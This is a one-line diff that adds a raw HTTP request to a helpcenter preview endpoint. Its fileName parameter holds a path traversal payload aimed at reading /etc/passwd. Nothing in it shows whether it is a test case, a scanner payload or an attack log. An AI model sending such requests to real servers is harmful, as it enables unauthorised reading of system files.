@@ -1,0 +1,1 @@
+GET /api/query/helpcenter/api/v2/preview?fileName=../../../../../../../../etc/passwd HTTP/1.1
